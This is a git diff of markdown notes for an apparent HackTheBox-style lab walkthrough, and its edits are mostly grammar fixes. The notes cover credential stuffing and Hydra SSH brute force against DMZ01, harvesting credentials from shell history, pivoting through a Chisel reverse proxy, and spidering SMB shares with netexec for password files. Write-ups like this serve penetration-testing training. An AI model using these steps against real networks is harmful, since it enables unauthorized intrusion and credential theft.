@@ -2,12 +2,13 @@
 ![[Screenshot 2026-11-25 at 10.54.58 PM.png]]
 
 # 🧠 The Plan
-- `JUMP01`, `FILE01`, `DC01` reside on a private subnet. Basically we cant access it from our attack machine
-- How we know that. all of them got the same octet 1st till 3rd. 
+- `JUMP01`, `FILE01`, `DC01` reside on a private subnet. Basically, we can't access it from our attack machine.
+- How we know that, all of them got the same octet 1st till 3rd. 
 - We can only gain access through `DMZ01` since this one got external IP address.
-- So we need to create a reverse proxy from `DMZ01` to our attack box.
-- After that we can pivot ourselves from `DMZ01` to the rest of the other host
+- Create a reverse proxy from `DMZ01` to our attack box.
+- After that we can pivot ourselves from `DMZ01` to the rest of the other host.
 
+---
 # Initial Recon & Credential Stuffing (DMZ01)
 - We know an employee named Betty Jayde and she uses the same password across multiple websites `Texas123!@#` 
 - So we need to figure out her username. We can generate a list of username using [[Namebuster]] using her name and save it in a file
@@ -29,7 +30,7 @@ nmap -sC -sV 10.129.234.116
 |_  256 2e:c2:41:66:46:ef:b6:81:95:d5:aa:35:23:94:55:38 (ED25519)
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
-- From here we discover port 22 which is running SSH service is open.
+- From here, we discover port 22 which is running SSH service is open.
 - Now we can bruteforce it using [[Hydra]] with our usernames.txt and the given password
 
 ```bash
@@ -72,8 +73,9 @@ history | grep ssh
 ```
 - We discover credential for `FILE01`. Save the credential inside a txt file for future reference. 
 
+---
 ### Pivoting Setup(Chisel)
-- Before anything else. Lets setup a reverse proxy through `DMZ01` to our attack box using [[Chisel]]
+- Before anything else, lets setup a reverse proxy through `DMZ01` to our attack box using [[Chisel]]
 - We transfer the chisel file to `DMZ01` using [[01 - Linux Transfer Overview]]
 - We start the chisel in our box and connect it from `DMZ01`
 ```bash
@@ -106,7 +108,7 @@ SMB         172.16.119.10   445    FILE01           TRANSFER        READ,WRITE
 ```
 
 - From here we discover the Active Directory Domain Name. Which is `nexura.htb` make note about this coz some tools require to use it
-- After that we run this to spider across the share. Looking for a pattern with password on its file name
+- After that, we run this to spider across the share. Looking for a pattern with password on its file name
 ```bash
 proxychains netexec smb 172.16.119.10 -u "hwilliam" -p "dealer-*******-gym1" --spider HR --pattern password 
 
@@ -121,7 +123,7 @@ SMB         172.16.119.10   445    FILE01           //172.16.119.10/HR/Archive/E
 SMB         172.16.119.10   445    FILE01           //172.16.119.10/HR/Archive/Password Policy OUTDATED.doc [lastm:'2025-04-29 12:10' size:32768]
 ```
 
-- We only need the one with the extension psafe3. Coz if you RDP to `JUMP01` you will see a program named password safe 3. This one use psafe3 file extension
+- We only need the one with the extension psafe3. Because, if you RDP to `JUMP01` you will see a program named password safe 3. This one use psafe3 file extension
 
 ```bash
 # Now we connect through SMB
